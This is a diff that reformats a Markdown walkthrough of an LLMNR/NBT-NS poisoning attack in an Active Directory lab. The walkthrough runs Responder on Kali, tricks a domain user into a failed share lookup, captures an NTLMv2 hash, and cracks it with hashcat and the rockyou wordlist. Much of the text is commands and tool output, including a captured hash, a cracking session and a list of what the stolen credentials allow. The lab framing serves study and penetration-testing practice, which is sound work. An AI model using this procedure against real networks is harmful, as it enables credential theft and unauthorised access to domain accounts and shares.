@@ -1,8 +1,9 @@
-## LLMNR poisoning ##
+# LLMNR poisoning 
 
+## What is LLMNR poisining?
 When a domain user typos on a file search or searches for a file that does not exist then theres a broadcast served to the entire local network asking: "hey who is X?". usualy DNS answers and if the file does not exist in the DNS server then LLMNR/NBT-NS gets triggered and now any machine on the network can answer the question.
 
-The attack:
+## The attack chain:
 since it's a broadcast, any machine can answer, including your Kali box, lying "yes, that's me." Victim then sends creds (as an NTLM hash) straight to you.
 
 before running check if responder is installed. 
@@ -18,12 +19,11 @@ sudo ss -tulnp | grep -E '53|5355'
 ```
 
 to ensure the ports are not used by the system you need to get no output, like this:
-┌──(kali㉿kali)-[~]
-└─$ sudo ss -tulnp | grep -E '53|5355'
-                                                                                                            
-┌──(kali㉿kali)-[~]
-└─$ 
 
+```bash
+sudo ss -tulnp | grep -E '53|5355'
+```
+                                                                                                   
 Empty output = good, nothing's holding those ports. Responder can bind clean.
 
 Now check what network interface does your Kali use to reach the lab network:
@@ -41,15 +41,12 @@ sudo responder -I eth0
 ```
 
 Output needs to look like this:
-
-┌──(kali㉿kali)-[~]
-└─$ sudo responder -I eth0
-                                         __
+```bash
   .----.-----.-----.-----.-----.-----.--|  |.-----.----.
+
   |   _|  -__|__ --|  _  |  _  |     |  _  ||  -__|   _|
   |__| |_____|_____|   __|_____|__|__|_____||_____|__|
                    |__|
-
 
 [*] Tips jar:
     USDT -> 0xCc98c1D3b8cd9b717b5257827102940e4E17A19A
@@ -116,16 +113,17 @@ Output needs to look like this:
 [+] Listening for events...                                                                                 
 
 finishing with:
-"[+] Listening for events..."                                                                                 
-
+"[+] Listening for events..."
+```
 Now go on a domain user accout and in the file explorer press WIN + L to reach the address bar. 
 than trigger a lookup failure. type a fake share path that doesn't exist, like \\filesharewrong\test
 
 after that- look at responder and search for yelow text looking like this: 
+```bash
 [WebDAV] NTLMv2 Client   : fe80::f769:8ff7:498e:b0b9
 [WebDAV] NTLMv2 Username : AD-LAB\Sima Arusi
 [WebDAV] NTLMv2 Hash     : Sima Arusi::AD-LAB:cd2585eff3a711f5:AC46A2464B31F94239445DAD8D1E9DCB:01010000000000007F65AED16A36DD01AB6C3CBA096345200000000002000800310047003900370001001E00570049004E002D00430039004800310053004A005A0036004B00410058000400140031004700390037002E004C004F00430041004C0003003400570049004E002D00430039004800310053004A005A0036004B00410058002E0031004700390037002E004C004F00430041004C000500140031004700390037002E004C004F00430041004C000800300030000000000000000000000000200000B633B89BA14132A4B87E3A75DE04DF61909552DB2586D6FD637A5F2CE758C7B50A001000000000000000000000000000000000000900320048005400540050002F00660069006C00650073006800610072006500770072006F006E0067002E006C006F00630061006C000000000000000000  
-
+```
 if you got until here then you successfuly just captured the domain user's NTLMv2 hash.
 
 now save that hash to a file to crack it with hashcat:
@@ -133,7 +131,7 @@ now save that hash to a file to crack it with hashcat:
 echo "Sima Arusi::AD-LAB:cd258566ff3a711f5:AC46A246456B31F94239445DAD8D1E9DCB:01010000000000007F65AED16A36DD01AB6C3CB456A0963452000000000020008003100456447003900370001001E00570049004E002D00430039004800310053004A005A0036004B0041005800040045140031004700390037002E004C004F0046430646041004C00030464503400570049004E002D004304565039004800310053004A005A0036004B00410058002E0031004700390037002E004C004F00430041004C000500140031004700390037002E004C004F00430041004C0008003000300000000064560000000000000000200000B633B89BA14132465A4B87E3A75DE04DF6194569552DB2586D6FD637A5F2CE758C7B50A001000000000000000000000000000000000000900320048005400540050002F00660069006C00656505640730068006100764246006500770072006F00456E0067002E006C006F00630061456006C000000000000000000" > sima_hash.txt
 ```
 ----------------------
-ITS NOT MY ACTUAL HASH... 
+(ITS NOT MY ACTUAL HASH...)
 ----------------------
 
 now crack it with hashcat:
@@ -142,6 +140,7 @@ hashcat -m 5600 sima_hash.txt /usr/share/wordlists/rockyou.txt
 ```
 
 wait for it to finish and check status:
+```bash
 hashcat (v7.1.2) starting
 
 OpenCL API (OpenCL 3.0 PoCL 6.0+debian  Linux, None+Asserts, RELOC, SPIR-V, LLVM 18.1.8, SLEEF, DISTRO, POCL_DEBUG) - Platform #1 [The pocl project]
@@ -202,14 +201,18 @@ Hardware.Mon.#01.: Util: 31%
 
 Started: Thu Aug 27 17:38:10 2026
 Stopped: Thu Aug 27 17:38:11 2026
-
+```
 after cracking:
 You now have valid domain creds for a domain user.
 
 now you can:
+
 1: Log into any domain-joined machine (locally, if allowed)
+
 2: Browse the AD directory (that's how BloodHound worked without admin rights — remember?)
+
 3: Read most shares that don't restrict by group
+
 4: Send authenticated requests to services expecting a domain login
 
 END ATTACK.
